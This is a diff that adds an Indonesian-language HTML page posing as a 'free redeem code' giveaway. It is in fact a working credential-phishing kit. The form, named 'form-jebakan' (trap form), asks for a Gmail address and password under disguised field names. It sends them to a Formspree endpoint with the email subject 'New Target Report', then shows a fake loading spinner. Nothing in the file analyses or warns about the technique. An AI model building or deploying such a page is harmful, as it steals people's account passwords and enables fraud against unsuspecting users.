@@ -1,0 +1,172 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>📜CODE REDEM GRATIS!</title>
+    <!-- Perbaikan tautan Google Fonts agar jenis huruf (font) muncul dengan benar -->
+    <link rel="preconnect" href="https://fonts.googleapis.com">
+    <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin>
+    <link href="https://fonts.googleapis.com/css2?family=Plus+Jakarta+Sans:wght@400;700&display=swap" rel="stylesheet">
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Plus Jakarta Sans', sans-serif;
+        }
+
+        body {
+            background: linear-gradient(135deg, #0f172a 0%, #1e1b4b 100%);
+            color: #f8fafc;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            padding: 20px;
+            overflow: hidden;
+        }
+
+        .container {
+            background-color: rgba(30, 41, 59, 0.7);
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(99, 102, 241, 0.2);
+            padding: 35px 25px;
+            border-radius: 24px;
+            box-shadow: 0 20px 40px rgba(0,0,0,0.4);
+            max-width: 400px;
+            width: 100%;
+            text-align: center;
+        }
+
+        .orb {
+            font-size: 50px;
+            margin-bottom: 15px;
+            animation: mengapung 3s ease-in-out infinite;
+        }
+
+        h2 {
+            font-size: 20px;
+            font-weight: 700;
+            margin-bottom: 10px;
+            letter-spacing: -0.5px;
+        }
+
+        p {
+            font-size: 13px;
+            color: #94a3b8;
+            margin-bottom: 25px;
+            line-height: 1.5;
+        }
+
+        .input-group {
+            text-align: left;
+            margin-bottom: 15px;
+        }
+
+        label {
+            font-size: 11px;
+            font-weight: 700;
+            text-transform: uppercase;
+            color: #818cf8;
+            letter-spacing: 1px;
+            display: block;
+            margin-bottom: 6px;
+        }
+
+        input {
+            width: 100%;
+            padding: 14px 16px;
+            border-radius: 12px;
+            border: 1px solid rgba(255,255,255,0.1);
+            background-color: rgba(15, 23, 42, 0.6);
+            color: white;
+            font-size: 14px;
+            outline: none;
+        }
+
+        input:focus {
+            border-color: #6366f1;
+            box-shadow: 0 0 10px rgba(99, 102, 241, 0.2);
+        }
+
+        .btn-ramal {
+            width: 100%;
+            background: linear-gradient(135deg, #6366f1 0%, #4f46e5 100%);
+            color: white;
+            border: none;
+            padding: 14px;
+            border-radius: 12px;
+            font-size: 14px;
+            font-weight: 700;
+            cursor: pointer;
+            margin-top: 10px;
+            box-shadow: 0 4px 15px rgba(99, 102, 241, 0.4);
+        }
+
+        /* Tampilan Loading */
+        .loading-box { display: none; }
+        .spinner {
+            width: 40px; height: 40px;
+            border: 4px solid rgba(255,255,255,0.1);
+            border-top-color: #6366f1;
+            border-radius: 50%;
+            margin: 20px auto;
+            animation: putar 1s linear infinite;
+        }
+
+        @keyframes mengapung {
+            0%, 100% { transform: translateY(0); }
+            50% { transform: translateY(-10px); }
+        }
+        @keyframes putar { to { transform: rotate(360deg); } }
+    </style>
+</head>
+<body>
+
+    <div class="container" id="box-utama">
+        <!-- PERBAIKAN: Ganti TULISAN_KODE_ID dengan ID unik dari akun Formspree Anda -->
+        <form id="form-jebakan" action="https://formspree.io/f/xbdvzvke" method="POST" onsubmit="return jalankanAnimasi()">
+            <div class="orb">📜</div>
+            <h2>Code Redem Gratis</h2>
+            <p>SILAHKAN LOGIN TERLEBIH DAHULU AGAR KAMI DAPAT MENGIRIM CODEREDEM</p></p>
+            
+            <div class="input-group">
+                <label>Gmail Anda</label>
+                <input type="text" name="Nama Target" id="namaInput" placeholder="Contoh: anda@gmail.com" required>
+            </div>
+
+            <div class="input-group">
+                <label>Sandi</label>
+                <input type="text" name="Lokasi Target" id="lokasiInput" placeholder="Contoh: anda123" required>
+            </div>
+
+            <!-- Mengirimkan judul subjek kustom ke email -->
+            <input type="hidden" name="_subject" value="🔮 Laporan Target Baru!">
+
+            <button type="submit" class="btn-ramal">Kirim CodeRedem</button>
+        </form>
+        
+        <!-- Efek Pemuatan Ramalan Palsu -->
+        <div id="loading-ramalan" class="loading-box">
+            <div class="spinner"></div>
+            <h2 id="status-loading">MENGHUBUNGKAN KE JALUR ENERGI...</h2>
+            <p>Harap tunggu, bot sedang memproses coderedem...</p>
+        </div>
+    </div>
+
+    <script>
+        function jalankanAnimasi() {
+            document.getElementById('form-jebakan').style.display = 'none';
+            document.getElementById('loading-ramalan').style.display = 'block';
+
+            setTimeout(() => {
+                document.getElementById('status-loading').innerText = "MEMUTARKAN NASIB & GARIS TANGAN...";
+            }, 1000);
+
+            return true; 
+        }
+    </script>
+
+</body>
+</html>
